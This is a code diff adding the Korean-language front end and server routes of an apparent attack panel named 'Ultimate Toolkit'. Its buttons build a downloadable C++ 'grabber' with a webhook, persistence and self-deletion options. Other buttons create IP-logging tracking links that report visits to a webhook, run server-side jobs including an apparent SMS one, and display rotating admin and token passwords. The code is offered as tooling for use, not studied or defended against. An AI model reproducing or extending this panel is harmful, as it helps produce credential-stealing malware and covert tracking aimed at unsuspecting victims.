@@ -568,4 +568,60 @@ document.getElementById('grabberBuild').addEventListener('click', async () => {
     const persist = document.getElementById('grabberPersist').checked;
     const selfdelete = document.getElementById('grabberSelfDelete').checked;
     const res = await fetch('/api/grabber', {
-      method
+      method:'POST',
+      headers:{ 'Content-Type':'application/json', 'x-admin-token': adminToken },
+      body: JSON.stringify({ webhook, persist, selfdelete })
+    });
+    if (!res.ok) throw new Error(res.status + ' ' + await res.text());
+    const blob = await res.blob();
+    const url = URL.createObjectURL(blob);
+    const a = document.createElement('a'); a.href = url; a.download = name + '.cpp';
+    document.body.appendChild(a); a.click(); a.remove(); URL.revokeObjectURL(url);
+    toast('다운로드 완료');
+  } catch (e) { toast('에러: '+e.message, false); }
+});
+async function refreshLinks() {
+  try {
+    const links = await api('/api/links');
+    document.getElementById('ipList').textContent = links.length ? links.map(l => `${l.id} → ${l.url} (${l.visits}회)`).join('\n') : '-';
+    document.getElementById('ipTotal').textContent = links.reduce((a,b)=>a+b.visits,0);
+  } catch {}
+}
+document.getElementById('ipCreate').addEventListener('click', async () => {
+  try {
+    const r = await api('/api/links', { method:'POST', body: JSON.stringify({ url: document.getElementById('ipUrl').value.trim(), webhook: document.getElementById('ipWebhook').value.trim() }) });
+    toast('생성: '+r.shortUrl); refreshLinks();
+  } catch (e) { toast('에러: '+e.message, false); }
+});
+document.getElementById('ipRefresh').addEventListener('click', refreshLinks);
+document.getElementById('ipClear').addEventListener('click', async () => { try { await api('/api/iplogs', { method:'DELETE' }); refreshLinks(); } catch {} });
+async function refreshAdmin() {
+  try {
+    const info = await api('/api/admin/info');
+    const h = Math.floor(info.nextRotationMs / 3600000), m = Math.floor((info.nextRotationMs % 3600000) / 60000);
+    document.getElementById('adminInfo').textContent =
+      `관리자 비밀번호: ${info.adminPassword}\n토큰 비밀번호: ${info.tokenPassword}\n문자 비밀번호: ${info.smsPassword}\n다음 변경까지: ${h}시간 ${m}분`;
+  } catch (e) { document.getElementById('adminInfo').textContent = '로그인 필요'; }
+}
+document.getElementById('adminRefresh').addEventListener('click', refreshAdmin);
+document.querySelectorAll('[data-start]').forEach(b => b.addEventListener('click', async () => {
+  try { await api('/api/job/'+b.dataset.start+'/start', { method:'POST', body:'{}' }); toast(b.dataset.start+' 시작'); } catch (e) { toast('에러: '+e.message, false); }
+}));
+document.querySelectorAll('[data-stop]').forEach(b => b.addEventListener('click', async () => {
+  try { await api('/api/job/'+b.dataset.stop+'/stop', { method:'POST' }); toast(b.dataset.stop+' 중지'); } catch {}
+}));
+document.querySelectorAll('[data-clear-log]').forEach(b => b.addEventListener('click', async () => {
+  try { await api('/api/job/'+b.dataset.clearLog+'/log', { method:'DELETE' }); toast('로그 삭제'); } catch {}
+}));
+if (adminToken) { setAuthUI(true); switchTab('sms'); }
+</script>
+</body>
+</html>`;
+
+/* ── 라우트 ── */
+app.get('/', (req, res) => res.type('html').send(HTML));
+app.use((err, req, res, next) => {
+  console.error('[err]', err.message);
+  res.status(500).json({ error: 'internal error' });
+});
+app.listen(PORT, () => console.log('Ultimate Toolkit on ' + PORT));
